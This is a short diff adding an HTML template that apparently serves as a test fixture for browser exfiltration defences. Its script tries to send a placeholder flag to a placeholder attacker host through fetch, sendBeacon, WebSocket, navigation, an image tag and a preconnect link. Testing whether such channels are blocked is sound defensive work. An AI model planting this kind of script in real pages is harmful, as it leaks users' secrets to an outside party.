@@ -1,0 +1,14 @@
+<script>
+const flag = '{{FLAG}}';
+const attacker = '{{ATTACKER}}';
+for (const attempt of [
+  () => fetch(`${attacker}/fetch?flag=${encodeURIComponent(flag)}`),
+  () => navigator.sendBeacon(`${attacker}/beacon?flag=${encodeURIComponent(flag)}`, flag),
+  () => new WebSocket(`${attacker.replace('http:', 'ws:')}/ws?flag=${encodeURIComponent(flag)}`),
+  () => { location.href = `${attacker}/navigation?flag=${encodeURIComponent(flag)}`; },
+]) {
+  try { attempt(); } catch {}
+}
+</script>
+<img src="{{ATTACKER}}/image?flag={{FLAG}}">
+<link rel="preconnect" href="{{ATTACKER}}">
